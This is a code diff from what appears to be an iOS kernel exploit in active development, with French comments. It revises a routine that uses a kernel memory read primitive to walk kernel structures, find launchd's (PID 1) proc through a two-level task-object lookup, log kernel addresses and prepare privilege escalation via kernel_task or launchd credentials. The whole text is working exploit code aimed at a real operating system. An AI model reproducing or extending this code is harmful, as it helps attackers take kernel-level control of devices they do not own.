@@ -1660,7 +1660,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v136: B1b -- MESURE PURE: SpringBoard, geometrie du proc corrigee.
+    // v137: B1b -- MESURE PURE: SpringBoard, geometrie du proc corrigee.
     //
     // v135 a etabli deux choses :
     //   - la resolution GARDEE du hash PID fonctionne : le pid 1 est lu a
@@ -1707,7 +1707,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         NSString *resume = [NSProcessInfo.processInfo.environment
             objectForKey:@"KRW_RESUME_PROC"];
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v136 slide=%#llx selfpid=%d resume=%@",
+            @"B1b_SYNC v137 slide=%#llx selfpid=%d resume=%@",
             slide, getpid(), resume ?: @"(aucune)"]];
 
         // ===== S1: point de depart =====
@@ -1755,15 +1755,27 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 int sPid = krw_kreadbuf(dec + 0x18, &pid, sizeof(pid));
                 b1bOps++;
                 if (sPid == KRWStatusOK && pid == 1) {
-                    // le proc est la VALEUR lue a dec+0x30, pas dec+0x30
-                    uint64_t rawProc = 0;
-                    int sProc = krw_kreadbuf(dec + 0x30, &rawProc, sizeof(rawProc));
+                    // DEUX niveaux, comme notre code de chaine :
+                    //   taskObject = *(link + 0x10), puis proc = *(taskObject + 0x20)
+                    // v137 n'en faisait qu'un (lecture de link+0x30) et trouvait 0.
+                    uint64_t rawTask = 0;
+                    int sTask = krw_kreadbuf(dec + 0x10, &rawTask, sizeof(rawTask));
                     b1bOps++;
-                    uint64_t cand = dec39(rawProc);
+                    uint64_t taskObj = dec39(rawTask);
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S1_PROC link=%#llx rawProc=%#llx dec=%#llx st=%d safe=%d ops=%d",
-                        dec, rawProc, cand, sProc, safe(cand) ? 1 : 0, b1bOps]];
-                    if (sProc == KRWStatusOK && safe(cand)) startProc = cand;
+                        @"S1_TASK link=%#llx rawTask=%#llx taskObj=%#llx st=%d safe=%d ops=%d",
+                        dec, rawTask, taskObj, sTask, safe(taskObj) ? 1 : 0, b1bOps]];
+                    if (sTask == KRWStatusOK && safe(taskObj) && safe(taskObj + 0x20)) {
+                        uint64_t rawProc = 0;
+                        int sProc = krw_kreadbuf(taskObj + 0x20, &rawProc,
+                            sizeof(rawProc));
+                        b1bOps++;
+                        uint64_t cand = dec39(rawProc);
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S1_PROC taskObj=%#llx rawProc=%#llx proc=%#llx st=%d safe=%d ops=%d",
+                            taskObj, rawProc, cand, sProc, safe(cand) ? 1 : 0, b1bOps]];
+                        if (sProc == KRWStatusOK && safe(cand)) startProc = cand;
+                    }
                     break;
                 }
                 uint64_t nextLink = 0;
@@ -1833,7 +1845,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v136: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v137: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
